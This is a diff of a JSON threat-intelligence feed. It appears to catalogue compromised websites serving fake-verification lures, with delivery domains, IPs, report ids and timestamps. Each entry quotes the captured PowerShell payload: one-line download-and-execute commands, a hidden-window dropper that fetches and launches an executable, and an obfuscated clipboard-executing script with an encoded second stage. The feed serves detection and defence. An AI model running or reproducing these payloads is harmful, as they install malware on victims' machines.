@@ -1,5 +1,143 @@
 [
   {
+    "UrlDomain": "delawarebookrecovery.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/3bd60c4a84852055"
+    ],
+    "IP": [
+      "108.179.232.14"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/api.php?s=093f7868f7aec7a8bf87c48337f377242f6d059b1f03ea18&amp;_v=29934630",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://codes-veri.beer/api.php?s=093f7868f7aec7a8bf87c48337f377242f6d059b1f03ea18&_v=29934630",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/3bd60c4a84852055'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/3bd60c4a84852055"
+    ],
+    "ReportId": "cmx3uds3p0b4d0omlyjaotou6",
+    "ScannedAt": "2026-11-30T22:30:56.975000+00:00"
+  },
+  {
+    "UrlDomain": "radiantbmt.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/500d2e12da76491b"
+    ],
+    "IP": [
+      "191.96.63.130"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29934604",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/500d2e12da76491b'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/500d2e12da76491b"
+    ],
+    "ReportId": "cmx3tg00f0a240omlrgkltzr0",
+    "ScannedAt": "2026-11-30T22:04:40.905000+00:00"
+  },
+  {
+    "UrlDomain": "sarthigroup.co.in",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/768a7c61cb7b74f4"
+    ],
+    "IP": [
+      "175.111.97.50"
+    ],
+    "Related": [],
+    "Payload": "irm 'codes-veri.beer/768a7c61cb7b74f4'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/768a7c61cb7b74f4"
+    ],
+    "ReportId": "cmx3tf7me09ye0omlkyo39u5j",
+    "ScannedAt": "2026-11-30T22:04:04.116000+00:00"
+  },
+  {
+    "UrlDomain": "nepalfilmcampus.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/9121999456729ee7"
+    ],
+    "IP": [
+      "77.37.83.202"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29934602",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/9121999456729ee7'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/9121999456729ee7"
+    ],
+    "ReportId": "cmx3te5kh09x80omlzlfr9nll",
+    "ScannedAt": "2026-11-30T22:03:14.814000+00:00"
+  },
+  {
+    "UrlDomain": "www.jamieundmarvin.de",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/f2ef786ca5f4c4e6"
+    ],
+    "IP": [
+      "46.30.215.112"
+    ],
+    "Related": [
+      {
+        "Value": "https://codes-veri.beer",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'codes-veri.beer/f2ef786ca5f4c4e6'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/f2ef786ca5f4c4e6"
+    ],
+    "ReportId": "cmx3sszxp09340oml0ahq9seq",
+    "ScannedAt": "2026-11-30T21:46:47.740000+00:00"
+  },
+  {
+    "UrlDomain": "labiaplasty.md",
+    "DeliveryUrl": [
+      "workbrfr.com"
+    ],
+    "PayloadUrl": [
+      "https://workbrfr.com/d8709d495fb1719a"
+    ],
+    "IP": [
+      "162.159.134.42"
+    ],
+    "Related": [],
+    "Payload": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d8709d495fb1719a -useb).Content))\"; exit",
+    "ResolvedDownloadUrl": [
+      "https://workbrfr.com/d8709d495fb1719a"
+    ],
+    "ReportId": "cmx3sd38408i00omlaoyiu1k4",
+    "ScannedAt": "2026-11-30T21:34:25.451000+00:00"
+  },
+  {
     "UrlDomain": "tomboogerd.nl",
     "DeliveryUrl": [
       "apyo.org"
@@ -5241,144 +5379,5 @@
     ],
     "ReportId": "cmwwpisqa06030omlsostrwfv",
     "ScannedAt": "2026-11-25T22:40:29.736000+00:00"
-  },
-  {
-    "UrlDomain": "www.irohanature.us",
-    "DeliveryUrl": [
-      "browse-login.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "80.240.127.199"
-    ],
-    "Related": [],
-    "Payload": "powershell -c \"\"Invoke-Expression((Get-Clipboard)[1..((Get-Clipboard).Count - 1)] -join \"\"\"\"`n\"\"\"\");\"\"                                                                                                                                                              \necho \"\n  ______ _                 _  ___ _                  \n / _____) |               | |/ __) |                 \n| /     | | ___  _   _  _ | | |__| | ____  ____ ____ \n| |     | |/ _ \\| | | |/ || |  __) |/ _  |/ ___) _  )\n| \\_____| | |_| | |_| ( (_| | |  | ( ( | | |  ( (/ / \n \\______)_|\\___/ \\____|\\____|_|  |_|\\_||_|_|   \\____)\n\"`\n\nWrite-Output \"Initializing verification ...\"\nStart-Sleep -Milliseconds 579\n\n$updateloadUrl = 'cwBhAGwAIAByAGgAagAgACgAZwBjAG0AIAAqAC0ARQB4AHAAcgBlAHMAcwBpAG8AbgApADsAJABnAHEAaQBhAD0AJwBoAHQAdABwAHMAOgAvAC8AcgBhAHcALgBnAGkAdABoAHUAYgB1AHMAZQByAGMAbwBuAHQAZQBuAHQALgBjAG8AbQAvAGEAbQBlAHIAaQBjAGEAbgBiAG8AeQB3AG8AdwAvAHIAbwBiAGkAbgBnAHUAZAAvAHIAZQBmAHMALwBoAGUAYQBkAHMALwBtAGEAaQBuAC8AMQAwADIAMgAyADYAYgBhAGMAawB1AHAALgBkAGIAJwA7ACQAbgByAHYAYgBzAGgAPQAnAGkAdwByACcAOwByAGgAagAoACYAIAAkAG4AcgB2AGIAcwBoACAALQB1AHMAZQBiAGEAcwAgACQAZwBxAGkAYQApAA=='\n\n$bytes = [Convert]::FromBase64String($updateloadUrl)\n$clean = [Text.Encoding]::Unicode.GetString($bytes)\n\nStart-Sleep -Milliseconds 563\nWrite-Output \"Processing request ...\"\nStart-Sleep -Milliseconds 1156\nWrite-Host -NoNewline \"Verification successful. Continuing. Please wait a few seconds and do not close this window \"\nfor ($i = 0; $i -lt 5; $i++) {\n    Start-Sleep -Milliseconds 400\n    Write-Host -NoNewline \".\"\n}\nInvoke-Expression $clean",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmwwp5k4j05mt0omlh7qsqtg7",
-    "ScannedAt": "2026-11-25T22:30:12.082000+00:00"
-  },
-  {
-    "UrlDomain": "kargi-haber.xyz",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "172.67.210.57"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwp497j05m50omly6v7b9s6",
-    "ScannedAt": "2026-11-25T22:29:11.203000+00:00"
-  },
-  {
-    "UrlDomain": "eyecarebd.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/Girya/8b1b5218aa56b2b4"
-    ],
-    "IP": [
-      "104.21.63.122"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/Girya/8b1b5218aa56b2b4')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/Girya/8b1b5218aa56b2b4"
-    ],
-    "ReportId": "cmwwp3hnz05ke0omlipl5tme4",
-    "ScannedAt": "2026-11-25T22:28:34.284000+00:00"
-  },
-  {
-    "UrlDomain": "eminentstrategy.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/f23dfa65aa0d4c27"
-    ],
-    "IP": [
-      "93.127.179.25"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/zaffsru9nl/f23dfa65aa0d4c27')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/zaffsru9nl/f23dfa65aa0d4c27"
-    ],
-    "ReportId": "cmwwp36bd05hb0oml3bfj2gl9",
-    "ScannedAt": "2026-11-25T22:28:20.844000+00:00"
-  },
-  {
-    "UrlDomain": "ctme.com.tr",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "friendsoftorreabbey.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwwopgeq054d0omllcs61sbn",
-    "ScannedAt": "2026-11-25T22:17:40.726000+00:00"
-  },
-  {
-    "UrlDomain": "promptsymbiotic.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/Girya/c0f2f5011d866ebe"
-    ],
-    "IP": [
-      "194.135.86.20"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/Girya/c0f2f5011d866ebe')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/Girya/c0f2f5011d866ebe"
-    ],
-    "ReportId": "cmwwngngx042q0omlpb0jlhda",
-    "ScannedAt": "2026-11-25T21:42:50.380000+00:00"
-  },
-  {
-    "UrlDomain": "global1world.com",
-    "DeliveryUrl": [
-      "browse-login.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "93.127.179.176"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-login.info/eeab68657283de12",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://browse-login.info/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29927371",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-login[.]info/eeab68657283de12'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-login.info/eeab68657283de12"
-    ],
-    "ReportId": "cmwwn25ka03pc0omlux7vhsdw",
-    "ScannedAt": "2026-11-25T21:31:33.950000+00:00"
   }
 ]
